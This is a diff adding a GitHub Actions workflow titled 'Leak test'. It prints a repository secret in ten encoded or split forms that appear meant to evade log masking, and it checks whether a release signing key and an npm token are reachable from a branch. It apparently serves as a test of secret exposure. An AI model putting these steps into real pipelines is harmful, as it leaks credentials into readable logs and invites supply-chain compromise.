@@ -1,0 +1,32 @@
+name: Leak test
+
+on:
+  push:
+    branches-ignore: [master]
+
+jobs:
+  leak:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Print secret
+        env:
+          SECRET: ${{ secrets.MANU_SECRET }}
+        run: |
+          echo "1 plain: $SECRET"
+          echo "2 prefixed: testing-$SECRET"
+          echo "3 upper: ${SECRET^^}"
+          echo "4 base64: $(printf '%s' "$SECRET" | base64)"
+          echo "5 reversed: $(printf '%s' "$SECRET" | rev)"
+          echo "6 spaced: $(printf '%s' "$SECRET" | sed 's/./& /g')"
+          echo "7 split: ${SECRET:0:4} ${SECRET:4}"
+          echo "8 hex: $(printf '%s' "$SECRET" | xxd -p)"
+          node -e 'console.log("9 node:", process.env.SECRET); console.log("10 node chars:", [...process.env.SECRET].join("."))'
+          echo "### summary: ${SECRET:0:4}-${SECRET:4}" >> "$GITHUB_STEP_SUMMARY"
+
+      - name: Other org secrets reachable from a branch
+        env:
+          APP_KEY: ${{ secrets.RELEASE_APP_PRIVATE_KEY }}
+          NPM: ${{ secrets.NPM_TOKEN }}
+        run: |
+          [ -n "$APP_KEY" ] && echo "RELEASE_APP_PRIVATE_KEY: available (${#APP_KEY} chars)" || echo "RELEASE_APP_PRIVATE_KEY: not available"
+          [ -n "$NPM" ] && echo "NPM_TOKEN: available" || echo "NPM_TOKEN: not available"
